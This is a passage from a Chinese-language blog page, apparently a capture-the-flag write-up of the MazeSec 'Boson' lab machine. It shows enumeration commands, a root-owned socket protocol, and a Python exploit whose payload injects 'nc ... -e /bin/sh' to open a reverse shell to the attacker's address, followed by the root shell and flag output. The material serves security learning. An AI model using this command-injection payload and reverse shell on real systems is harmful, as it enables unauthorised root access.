+</span></span><span class="line"><span class="cl"><span class="nv">uid</span><span class="o">=</span>102<span class="o">(</span>boson<span class="o">)</span> <span class="nv">gid</span><span class="o">=</span>103<span class="o">(</span>boson<span class="o">)</span> <span class="nv">groups</span><span class="o">=</span>103<span class="o">(</span>boson<span class="o">)</span>,103<span class="o">(</span>boson<span class="o">)</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>稳定 Shell：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">python3</span> <span class="o">-</span><span class="n">c</span> <span class="s2">&#34;import pty;pty.spawn(&#39;/bin/bash&#39;);&#34;</span>                                        
+</span></span><span class="line"><span class="cl"><span class="o">^</span><span class="n">Z</span>                                                                                
+</span></span><span class="line"><span class="cl"><span class="n">stty</span> <span class="n">raw</span> <span class="o">-</span><span class="n">echo</span><span class="p">;</span><span class="n">fg</span>                                                                      
+</span></span><span class="line"><span class="cl"><span class="k">export</span> <span class="n">TERM</span><span class="o">=</span><span class="n">xterm</span>                                             
+</span></span></code></pre></td></tr></table>
+</div>
+</div><h2 id="提权">提权
+</h2><p>查看 <code>/etc/passwd</code>，除 <code>root</code> 和 <code>boson</code> 外没有其他用户。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">Boson:~$ cat /etc/passwd
+</span></span><span class="line"><span class="cl">root:x:0:0:root:/root:/bin/bash
+</span></span><span class="line"><span class="cl">bin:x:1:1:bin:/bin:/sbin/nologin
+</span></span><span class="line"><span class="cl">daemon:x:2:2:daemon:/sbin:/sbin/nologin
+</span></span><span class="line"><span class="cl">lp:x:4:7:lp:/var/spool/lpd:/sbin/nologin
+</span></span><span class="line"><span class="cl">sync:x:5:0:sync:/sbin:/bin/sync
+</span></span><span class="line"><span class="cl">shutdown:x:6:0:shutdown:/sbin:/sbin/shutdown
+</span></span><span class="line"><span class="cl">halt:x:7:0:halt:/sbin:/sbin/halt
+</span></span><span class="line"><span class="cl">mail:x:8:12:mail:/var/mail:/sbin/nologin
+</span></span><span class="line"><span class="cl">news:x:9:13:news:/usr/lib/news:/sbin/nologin
+</span></span><span class="line"><span class="cl">uucp:x:10:14:uucp:/var/spool/uucppublic:/sbin/nologin
+</span></span><span class="line"><span class="cl">cron:x:16:16:cron:/var/spool/cron:/sbin/nologin
+</span></span><span class="line"><span class="cl">ftp:x:21:21::/var/lib/ftp:/sbin/nologin
+</span></span><span class="line"><span class="cl">sshd:x:22:22:sshd:/dev/null:/sbin/nologin
+</span></span><span class="line"><span class="cl">games:x:35:35:games:/usr/games:/sbin/nologin
+</span></span><span class="line"><span class="cl">ntp:x:123:123:NTP:/var/empty:/sbin/nologin
+</span></span><span class="line"><span class="cl">guest:x:405:100:guest:/dev/null:/sbin/nologin
+</span></span><span class="line"><span class="cl">nobody:x:65534:65534:nobody:/:/sbin/nologin
+</span></span><span class="line"><span class="cl">klogd:x:100:101:klogd:/dev/null:/sbin/nologin
+</span></span><span class="line"><span class="cl">apache:x:101:102:apache:/var/www:/sbin/nologin
+</span></span><span class="line"><span class="cl">boson:x:102:103::/home/boson:/bin/sh
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>做一些常规提权尝试，无果。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl"><span class="c1"># 查找文件 Capabilities</span>
+</span></span><span class="line"><span class="cl">getcap -r / 2&gt;/dev/null 
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1"># 查找所有 4000 权限的 SUID 文件</span>
+</span></span><span class="line"><span class="cl">find / -perm -4000 -type f 2&gt;/dev/null  
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1"># 查找开放的端口</span>
+</span></span><span class="line"><span class="cl">ss -tulnp 
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1"># 查看定时任务</span>
+</span></span><span class="line"><span class="cl">cat /etc/crontab
+</span></span><span class="line"><span class="cl">ls -la /etc/cron.d/
+</span></span><span class="line"><span class="cl">ls -la /var/spool/cron/crontabs/
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>在 <code>/opt</code> 目录下，找到文件 <code>/opt/boson/beam-protocol.md</code>，其中定义了协议 <code>BEAM CONTROL PROTOCOL v1 </code> 的用法，以及 Unix 套接字 <code>/run/boson/beam.sock</code>。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span><span class="lnt">26
+</span><span class="lnt">27
+</span><span class="lnt">28
+</span><span class="lnt">29
+</span><span class="lnt">30
+</span><span class="lnt">31
+</span><span class="lnt">32
+</span><span class="lnt">33
+</span><span class="lnt">34
+</span><span class="lnt">35
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">Boson:/$ cat /opt/boson/beam-protocol.md
+</span></span><span class="line"><span class="cl"><span class="c1"># BOSON LAB — BEAM CONTROL PROTOCOL v1</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">Socket: <span class="sb">`</span>/run/boson/beam.sock<span class="sb">`</span> <span class="o">(</span>unix stream, group <span class="sb">`</span>boson<span class="sb">`</span>, mode 0660<span class="o">)</span>.
+</span></span><span class="line"><span class="cl">The controller runs as root<span class="p">;</span> the <span class="sb">`</span>boson<span class="sb">`</span> service account may connect.
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1">## Request frame</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="p">|</span> field    <span class="p">|</span> size <span class="p">|</span> notes <span class="p">|</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span>----------<span class="p">|</span>------<span class="p">|</span>-------<span class="p">|</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span> magic    <span class="p">|</span> <span class="m">4</span>    <span class="p">|</span> <span class="sb">`</span>BEAM<span class="sb">`</span> <span class="p">|</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span> version  <span class="p">|</span> <span class="m">1</span>    <span class="p">|</span> <span class="sb">`</span>0x01<span class="sb">`</span> <span class="p">|</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span> <span class="nb">command</span>  <span class="p">|</span> <span class="m">1</span>    <span class="p">|</span> <span class="sb">`</span>0x01<span class="sb">`</span> PING · <span class="sb">`</span>0x02<span class="sb">`</span> STATUS · <span class="sb">`</span>0x03<span class="sb">`</span> CALIBRATE <span class="p">|</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span> sequence <span class="p">|</span> <span class="m">1</span>    <span class="p">|</span> arbitrary <span class="p">|</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span> length   <span class="p">|</span> <span class="m">2</span>    <span class="p">|</span> big-endian payload length <span class="o">(</span>max 1024<span class="o">)</span> <span class="p">|</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span> payload  <span class="p">|</span> n    <span class="p">|</span> command-specific <span class="p">|</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span> checksum <span class="p">|</span> <span class="m">1</span>    <span class="p">|</span> XOR of version, command, sequence, length bytes and payload <span class="p">|</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1">## Response frame</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="p">|</span> field    <span class="p">|</span> size <span class="p">|</span> notes <span class="p">|</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span>----------<span class="p">|</span>------<span class="p">|</span>-------<span class="p">|</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span> magic    <span class="p">|</span> <span class="m">4</span>    <span class="p">|</span> <span class="sb">`</span>BEAM<span class="sb">`</span> <span class="p">|</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span> version  <span class="p">|</span> <span class="m">1</span>    <span class="p">|</span> <span class="sb">`</span>0x01<span class="sb">`</span> <span class="p">|</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span> status   <span class="p">|</span> <span class="m">1</span>    <span class="p">|</span> <span class="sb">`</span>0<span class="sb">`</span> ok · <span class="sb">`</span>1<span class="sb">`</span> error <span class="p">|</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span> length   <span class="p">|</span> <span class="m">2</span>    <span class="p">|</span> big-endian payload length <span class="p">|</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span> payload  <span class="p">|</span> n    <span class="p">|</span> <span class="nb">command</span> output <span class="p">|</span>
+</span></span><span class="line"><span class="cl"><span class="p">|</span> checksum <span class="p">|</span> <span class="m">1</span>    <span class="p">|</span> XOR of version, status, length bytes and payload <span class="p">|</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="c1">## Commands</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">- <span class="sb">`</span>PING<span class="sb">`</span> — returns <span class="sb">`</span>PONG<span class="sb">`</span>.
+</span></span><span class="line"><span class="cl">- <span class="sb">`</span>STATUS<span class="sb">`</span> — returns the controller state.
+</span></span><span class="line"><span class="cl">- <span class="sb">`</span>CALIBRATE<span class="sb">`</span> — the payload is the calibration target. The daemon invokes
+</span></span><span class="line"><span class="cl">  <span class="sb">`</span>/usr/local/bin/beam-ctl calibrate <span class="s1">&#39;&lt;target&gt;&#39;</span><span class="sb">`</span> and returns its output.
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>套接字权限为 660，且属主为 root。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">Boson:/$ ls -l /run/boson/beam.sock
+</span></span><span class="line"><span class="cl">srw-rw----    <span class="m">1</span> root     boson            <span class="m">0</span> Nov <span class="m">26</span> 19:09 /run/boson/beam.sock
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>写脚本与之交互：</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">Boson:~$ cat exploit.py 
+</span></span><span class="line"><span class="cl">import socket
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nv">sock</span> <span class="o">=</span> <span class="s2">&#34;/run/boson/beam.sock&#34;</span>
+</span></span><span class="line"><span class="cl"><span class="c1"># payload：闭合单引号，执行反弹shell，注释掉后面的引号</span>
+</span></span><span class="line"><span class="cl"><span class="nv">payload</span> <span class="o">=</span> b<span class="s2">&#34;&#39; ; nc 10.40.102.70 1235 -e /bin/sh  ; #&#34;</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nv">magic</span> <span class="o">=</span> b<span class="s2">&#34;BEAM&#34;</span>
+</span></span><span class="line"><span class="cl"><span class="nv">ver</span> <span class="o">=</span> b<span class="s2">&#34;\x01&#34;</span>
+</span></span><span class="line"><span class="cl"><span class="nv">cmd</span> <span class="o">=</span> b<span class="s2">&#34;\x03&#34;</span>  <span class="c1"># CALIBRATE</span>
+</span></span><span class="line"><span class="cl"><span class="nv">seq</span> <span class="o">=</span> b<span class="s2">&#34;\x01&#34;</span>
+</span></span><span class="line"><span class="cl"><span class="nv">plen</span> <span class="o">=</span> len<span class="o">(</span>payload<span class="o">)</span>.to_bytes<span class="o">(</span>2, <span class="nv">byteorder</span><span class="o">=</span><span class="s2">&#34;big&#34;</span><span class="o">)</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nv">body</span> <span class="o">=</span> ver + cmd + seq + plen + payload
+</span></span><span class="line"><span class="cl"><span class="nv">cksum</span> <span class="o">=</span> <span class="m">0</span>
+</span></span><span class="line"><span class="cl"><span class="k">for</span> b in body:
+</span></span><span class="line"><span class="cl">    cksum ^<span class="o">=</span> b
+</span></span><span class="line"><span class="cl"><span class="nv">cksum</span> <span class="o">=</span> bytes<span class="o">([</span>cksum<span class="o">])</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nv">pkt</span> <span class="o">=</span> magic + body + cksum
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl"><span class="nv">s</span> <span class="o">=</span> socket.socket<span class="o">(</span>socket.AF_UNIX, socket.SOCK_STREAM<span class="o">)</span>
+</span></span><span class="line"><span class="cl">s.connect<span class="o">(</span>sock<span class="o">)</span>
+</span></span><span class="line"><span class="cl">s.send<span class="o">(</span>pkt<span class="o">)</span>
+</span></span><span class="line"><span class="cl">s.close<span class="o">()</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>成功接收到 root shell.</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">┌──<span class="o">(</span>root㉿kali<span class="o">)</span>-<span class="o">[</span>~/MazeSec/Boson<span class="o">]</span>
+</span></span><span class="line"><span class="cl">└─# nc -lvnp <span class="m">1235</span>
+</span></span><span class="line"><span class="cl">listening on <span class="o">[</span>any<span class="o">]</span> <span class="m">1235</span> ...
+</span></span><span class="line"><span class="cl">connect to <span class="o">[</span>10.40.102.70<span class="o">]</span> from <span class="o">(</span>UNKNOWN<span class="o">)</span> <span class="o">[</span>10.40.102.155<span class="o">]</span> <span class="m">35433</span>
+</span></span><span class="line"><span class="cl">id
+</span></span><span class="line"><span class="cl"><span class="nv">uid</span><span class="o">=</span>0<span class="o">(</span>root<span class="o">)</span> <span class="nv">gid</span><span class="o">=</span>0<span class="o">(</span>root<span class="o">)</span>
+</span></span><span class="line"><span class="cl"><span class="nb">pwd</span>
+</span></span><span class="line"><span class="cl">/
+</span></span><span class="line"><span class="cl">cat /root/root.txt
+</span></span><span class="line"><span class="cl">flag<span class="o">{</span>root-c49a6128a277a75f1ff621400b26cdbb<span class="o">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div>
+</section>
+
+
+    <footer class="article-footer">
+    
+
+    
+    <section class="article-copyright">
+        <svg xmlns="http://www.w3.org/2000/svg" class="icon icon-tabler icon-tabler-copyright" width="24" height="24" viewBox="0 0 24 24" stroke-width="2" stroke="currentColor" fill="none" stroke-linecap="round" stroke-linejoin="round">
+  <path stroke="none" d="M0 0h24v24H0z"/>
+  <circle cx="12" cy="12" r="9" />
+  <path d="M14.5 9a3.5 4 0 1 0 0 6" />
+</svg>
+
+
+
+        <span>Licensed under CC BY-NC-SA 4.0</span>
+    </section>
+    </footer>
+
+
+    
+</article>
+
+    
+
+    
+
+<aside class="related-content--wrapper">
+    <h2 class="section-title">相关文章</h2>
+    <div class="related-content">
+        <div class="flex article-list--tile">
+            
+                
+<article class="">
+    <a href="/p/mazesec-devot/">
+        
+        
+
+        <div class="article-details">
+            <h2 class="article-title">MazeSec Devot</h2>
+        </div>
+    </a>
+</article>
+
+            
+                
+<article class="">
+    <a href="/p/mazesec-sshhole/">
+        
+        
+
+        <div class="article-details">
+            <h2 class="article-title">Mazesec sshhole</h2>
+        </div>
+    </a>
+</article>
+
+            
+                
+<article class="">
+    <a href="/p/mazesec-pot/">
+        
+        
+
+        <div class="article-details">
+            <h2 class="article-title">MazeSec Pot</h2>
+        </div>
+    </a>
+</article>
+
+            
+        </div>
+    </div>
+</aside>
+
+     
+    
+        
+    
+
+    <footer class="site-footer">
+    <section class="copyright">
+        &copy; 
+        
+        2026 Sp1ke
+    </section>
+    
+    <section class="powerby">
+        
+            记录安全学习 <br/>
+        使用 <a href="https://gohugo.io/" target="_blank" rel="noopener">Hugo</a> 构建 <br />
+        主题 <b><a href="https://github.com/CaiJimmy/hugo-theme-stack" target="_blank" rel="noopener" data-version="3.26.0">Stack</a></b> 由 <a href="https://jimmycai.com" target="_blank" rel="noopener">Jimmy</a> 设计
+    </section>
+</footer>
+
+
+    
+<div class="pswp" tabindex="-1" role="dialog" aria-hidden="true">
+
+    
+    <div class="pswp__bg"></div>
+
+    
+    <div class="pswp__scroll-wrap">
+
+        
+        <div class="pswp__container">
+            <div class="pswp__item"></div>
+            <div class="pswp__item"></div>
+            <div class="pswp__item"></div>
+        </div>
+
+        
+        <div class="pswp__ui pswp__ui--hidden">
+
+            <div class="pswp__top-bar">
+
+                
+
+                <div class="pswp__counter"></div>
+
+                <button class="pswp__button pswp__button--close" title="Close (Esc)"></button>
+
+                <button class="pswp__button pswp__button--share" title="Share"></button>
+
+                <button class="pswp__button pswp__button--fs" title="Toggle fullscreen"></button>
+
+                <button class="pswp__button pswp__button--zoom" title="Zoom in/out"></button>
+
+                
+                
+                <div class="pswp__preloader">
+                    <div class="pswp__preloader__icn">
+                        <div class="pswp__preloader__cut">
+                            <div class="pswp__preloader__donut"></div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <div class="pswp__share-modal pswp__share-modal--hidden pswp__single-tap">
+                <div class="pswp__share-tooltip"></div>
+            </div>
+
+            <button class="pswp__button pswp__button--arrow--left" title="Previous (arrow left)">
+            </button>
+
+            <button class="pswp__button pswp__button--arrow--right" title="Next (arrow right)">
+            </button>
+
+            <div class="pswp__caption">
+                <div class="pswp__caption__center"></div>
+            </div>
+
+        </div>
+
+    </div>
+
+</div><script 
+                src="https://cdn.jsdelivr.net/npm/photoswipe@4.1.3/dist/photoswipe.min.js"integrity="sha256-ePwmChbbvXbsO02lbM3HoHbSHTHFAeChekF1xKJdleo="crossorigin="anonymous"
+                defer
+                >
+            </script><script 
+                src="https://cdn.jsdelivr.net/npm/photoswipe@4.1.3/dist/photoswipe-ui-default.min.js"integrity="sha256-UKkzOn/w1mBxRmLLGrSeyB4e1xbrp4xylgAWb3M42pU="crossorigin="anonymous"
+                defer
+                >
+            </script><link 
+                rel="stylesheet" 
+                href="https://cdn.jsdelivr.net/npm/photoswipe@4.1.3/dist/default-skin/default-skin.min.css"crossorigin="anonymous"
+            ><link 
+                rel="stylesheet" 
+                href="https://cdn.jsdelivr.net/npm/photoswipe@4.1.3/dist/photoswipe.min.css"crossorigin="anonymous"
+            >
+
+            </main>
+        </div>
+        <script 
+                src="https://cdn.jsdelivr.net/npm/node-vibrant@3.1.6/dist/vibrant.min.js"integrity="sha256-awcR2jno4kI5X0zL8ex0vi2z&#43;KMkF24hUW8WePSA9HM="crossorigin="anonymous"
+                
+                >
+            </script><script type="text/javascript" src="/ts/main.js" defer></script>
+<script>
+    (function () {
+        const customFont = document.createElement('link');
+        customFont.href = "https://fonts.googleapis.com/css2?family=Lato:wght@300;400;700&display=swap";
+
+        customFont.type = "text/css";
+        customFont.rel = "stylesheet";
+
+        document.head.appendChild(customFont);
+    }());
+</script>
+<style>
+.article-content .highlight-wrap {
+  position: relative;
+  overflow: hidden;
+  border-radius: var(--card-border-radius);
+}
+.article-content .highlight-wrap .highlight {
+  margin:0;
+}
+ 
+.article-content .highlight-wrap.collapse {
+  max-height: 380px;
+}
+ 
+.article-content .highlight-wrap.collapse::after {
+  content: "";
+  position: absolute;
+  left:0;
+  bottom:0;
+  width:100%;
+  height: 80px;
+  background: linear-gradient(transparent, var(--pre-background-color));
+  pointer-events: none;
+}
+ 
+.article-content .code-expand-btn {
+  position:absolute;
+  bottom:8px;
+  right:12px;
+  z-index:2;
+  border: none;
+  padding: 4px 8px;
+  border-radius: 6px;
+  background: var(--card-background);
+  color: var(--text-color);
+  cursor: pointer;
+}
+</style>
+<script>
+document.addEventListener('DOMContentLoaded', ()=>{
+  document.querySelectorAll('.highlight-wrap').forEach(wrap=>{
+    const btn = wrap.querySelector('.code-expand-btn');
+    btn.addEventListener('click', ()=>{
+      wrap.classList.toggle('collapse');
+      btn.innerText = wrap.classList.contains('collapse') ? "▼ 展开" : "▲ 收起";
+    })
+  })
+})
+</script>
+
+    </body>
+</html>
